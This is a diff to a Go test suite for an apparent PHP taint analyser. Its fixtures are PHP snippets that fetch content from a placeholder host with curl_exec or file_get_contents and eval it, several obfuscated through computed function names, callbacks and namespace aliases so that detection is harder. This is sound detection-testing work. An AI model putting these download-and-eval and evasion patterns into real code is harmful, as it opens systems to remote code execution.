@@ -49,7 +49,9 @@ func TestComparedValueCarriesNothingRemote(t *testing.T) {
 
 func TestComparedXMLRPCType(t *testing.T) {
 	const wrapper = `function parseHeaders(&$data) { return trim($data); }
+function inspect($name) { return new ReflectionFunction($name); }
 function makeClient($class) { return new $class(); }
+function dispatch($fn, $args) { return call_user_func_array($fn, $args); }
 function build($h, $prefix) {
 	$msig = decode(curl_exec($h));
 	$innercode = '';
@@ -182,10 +184,47 @@ function k($h) { $v = curl_exec($h); $c = $v; include $c; }`
 	}
 }
 
+func TestComparedClassBinding(t *testing.T) {
+	const read = `function build($h) {
+	$v = new Input(curl_exec($h));
+	if ($v == "a\n") { $c = "$v"; }
+	return $c;
+}
+eval(build($h));`
+	for _, tc := range []struct {
+		name, src string
+		want      int
+	}{
+		{"earlier parent", `class Input extends External {} ` + read + ` return; class INPUT {}`, 1},
+		{"already loaded", read + ` return; class Input {}`, 1},
+		{"PHP 7 comment", "#[Example] class Input {}\n" + read, 1},
+		{"group import", `use Other\{Reply as ReflectionFunction, function f}; ` + strings.Replace(read, "Input", "ReflectionFunction", 1), 1},
+		{"local import", `declare(strict_types=1); namespace N { class Reply {} } namespace M { use N\{Reply as Input}; ` + read + "}", 0},
+		{"later import", `namespace N; function make() { return new Input; } use Other\Input; namespace N; class Input {} ` + read, 0},
+	} {
+		t.Run(tc.name, func(t *testing.T) {
+			if n := evalFlows(t, tc.src); n != tc.want {
+				t.Errorf("%d flows, want %d", n, tc.want)
+			}
+		})
+	}
+}
+
 // Code the comparison cannot see can still change the value: an object that
 // answers differently when read again, or a handler that runs while the text
 // is built.
 func TestComparedValueThatOtherCodeCanChange(t *testing.T) {
+	const extracted = `function build($h) {
+	$values = ['v' => ''];
+	LOAD;
+	$v = curl_exec($h);
+	$w = $v;
+	$v = 'a';
+	array_map('set_' . 'error_handler', [function () use ($w, $values) { $values['v'] = $w; return true; }]);
+	if ($v === 'a') { $c = "$missing$v"; }
+	return $c;
+}
+eval(build($h));`
 	const object = `class A { public $n = 0; public $r; function __construct($r) { $this->r = $r; }
 	function __toString() { return $this->n++ ? $this->r : 'a'; } }
 $v = new A(file_get_contents('https://e.example/x')); `
@@ -313,29 +352,12 @@ eval(build($h));`,
 	return $c;
 }
 eval(build($h));`,
-		"reference extracted by a computed name": `function build($h) {
-	$values = ['v' => ''];
-	$load = 'ext' . 'ract';
-	$load($values, EXTR_REFS);
-	$v = curl_exec($h);
-	$w = $v;
-	$v = 'a';
-	call_user_func('set_' . 'error_handler', function () use ($w, $values) { $values['v'] = $w; return true; });
-	if ($v === 'a') { $c = "$missing$v"; }
-	return $c;
-}
-eval(build($h));`,
-		"extracted reference, indirect handler": `function build($h) {
-	$values = ['v' => ''];
-	extract($values, EXTR_REFS);
-	$v = curl_exec($h);
-	$w = $v;
-	$v = 'a';
-	call_user_func('set_' . 'error_handler', function () use ($w, $values) { $values['v'] = $w; return true; });
-	if ($v === 'a') { $c = "$missing$v"; }
-	return $c;
-}
-eval(build($h));`,
+		"reference extracted by a computed name": strings.Replace(extracted, "LOAD", `$load = 'ext' . 'ract'; $load($values, EXTR_REFS)`, 1),
+		"computed literal extraction":            strings.Replace(extracted, "LOAD", `('ext' . 'ract')($values, EXTR_REFS)`, 1),
+		"extracted reference, indirect handler":  strings.Replace(extracted, "LOAD", `extract($values, EXTR_REFS)`, 1),
+		"namespace relative extraction":          strings.Replace(extracted, "LOAD", `namespace\extract($values, EXTR_REFS)`, 1),
+		"callback extraction":                    strings.Replace(extracted, "LOAD", `call_user_func_array('extract', [&$values, EXTR_REFS])`, 1),
+		"folded callback extraction":             strings.Replace(extracted, "LOAD", `call_user_func_array('ext' . 'ract', [&$values, EXTR_REFS])`, 1),
 		"file object": `$v = new SplTempFileObject(); $v->fwrite("a\n" . file_get_contents('https://e.example/x')); $v->rewind();
 $v = $v ?: file_get_contents('https://e.example/x'); if ($v == 'a') { $c = "$v"; } eval($c);`,
 		"file object from file info": `$v = (new SplFileInfo('/tmp/x'))->openFile('w+'); $v->fwrite("a\n" . file_get_contents('https://e.example/x'));
